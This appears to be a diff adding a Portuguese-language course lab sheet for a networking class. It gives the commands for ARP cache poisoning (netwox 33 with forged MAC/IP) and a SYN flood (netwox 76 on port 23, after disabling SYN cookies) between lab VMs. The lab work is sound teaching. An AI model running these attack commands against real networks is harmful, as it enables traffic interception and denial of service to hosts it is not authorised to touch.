@@ -1,0 +1,90 @@
+=====================================================================
+COMANDOS DAS VMs (MULTIPASS) - LABORATORIO 06 REDES
+=====================================================================
+
+DADOS DAS MAQUINAS:
+- Host Observador (seu PC): 10.97.0.1
+- VM Atacante:              10.97.0.163 (interface: eth0)
+- VM Vitima:                10.97.0.27  (interface: eth0, MAC: 52:54:00:ac:0d:12)
+
+---------------------------------------------------------------------
+ABRIR OS TERMINAIS
+---------------------------------------------------------------------
+
+[TERMINAL 1 - HOST OBSERVADOR]
+# Use o proprio terminal do seu Ubuntu
+
+[TERMINAL 2 - ATACANTE]
+multipass shell atacante
+
+[TERMINAL 3 - VITIMA]
+multipass shell vitima
+
+
+=====================================================================
+TAREFA 1: ARP CACHE POISONING
+=====================================================================
+
+--- PASSO 1 (Terminal 3 - Vitima) ---
+cat /sys/class/net/eth0/address
+sudo ip neigh del 10.97.0.163 dev eth0 2>/dev/null || true
+arp -n
+
+--- PASSO 2 (Terminal 2 - Atacante) ---
+sudo netwox 33 -d eth0 -a 0C:0C:0C:0C:0C:0C -b 52:54:00:ac:0d:12 -c 2054 -e 2 -f 0C:0C:0C:0C:0C:0C -g 10.97.0.163 -h 52:54:00:ac:0d:12 -i 10.97.0.27
+
+--- PASSO 3 (Terminal 3 - Vitima) ---
+arp -n
+ping -c 2 10.97.0.163
+arp -n
+
+--- PASSO 4 (Terminal 2 - Atacante) ---
+sudo netwox 33 -d eth0 -a 0C:0C:0C:0C:0C:0C -b 52:54:00:ac:0d:12 -c 2054 -e 2 -f 0C:0C:0C:0C:0C:0C -g 10.97.0.163 -h 52:54:00:ac:0d:12 -i 10.97.0.27
+
+--- PASSO 5 (Terminal 3 - Vitima) ---
+arp -n
+
+
+=====================================================================
+TAREFA 2: INUNDACAO DE SYN
+=====================================================================
+
+--- PASSO 1 (Terminal 3 - Vitima) ---
+sudo ip neigh del 10.97.0.163 dev eth0 2>/dev/null || true
+sudo service openbsd-inetd start
+netstat -na | grep 23
+sudo sysctl -w net.ipv4.tcp_syncookies=0
+sudo sysctl -w net.ipv4.tcp_max_syn_backlog=256
+
+--- PASSO 2 (Terminal 1 - Host Observador) ---
+telnet 10.97.0.27
+# Para sair: Ctrl + ] depois digite quit e Enter
+
+--- PASSO 3 (Terminal 2 - Atacante) ---
+# Deixe este terminal rodando durante os Passos 4 e 5!
+ sudo netwox 76 -i 10.97.0.27 -p 23
+
+
+--- PASSO 4 (Terminal 3 - Vitima - rode UM comando de cada vez) ---
+sudo tcpdump -nn -i eth0 port 23 -c 15
+netstat -nat | grep SYN_RECV
+
+--- PASSO 5 (Terminal 1 - Host Observador) ---
+telnet 10.97.0.27
+# Mostre que trava em "Trying 10.97.0.27...", depois aperte Ctrl + C
+
+--- PASSO 6 (Terminal 2 - Atacante e Terminal 1 - Host) ---
+# No Terminal 2: aperte Ctrl + C para encerrar
+# No Terminal 1: teste novamente:
+telnet 10.97.0.27
+
+
+=====================================================================
+LIMPEZA APOS ENTREGAR O VIDEO
+=====================================================================
+./limpar_vms.sh
+
+
+
+//52:54:00:ac:0d:12
+
